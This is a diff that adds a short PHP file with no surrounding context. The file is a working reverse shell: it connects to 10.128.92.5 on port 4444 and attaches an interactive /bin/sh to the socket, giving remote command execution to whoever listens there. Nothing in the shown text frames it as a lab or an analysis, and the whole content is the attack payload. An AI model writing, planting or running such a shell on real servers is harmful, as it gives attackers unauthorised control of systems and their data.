@@ -1,0 +1,21 @@
+<?php
+$ip = "10.128.92.5";
+$port = 4444;
+$sock = fsockopen($ip, $port);
+if ($sock) {
+    $proc = proc_open(
+        "/bin/sh -i",
+        [
+            0 => $sock,
+            1 => $sock,
+            2 => $sock
+        ],
+        $pipes
+    );
+
+    if (is_resource($proc)) {
+        proc_close($proc);
+    }
+    fclose($sock);
+}
+?>
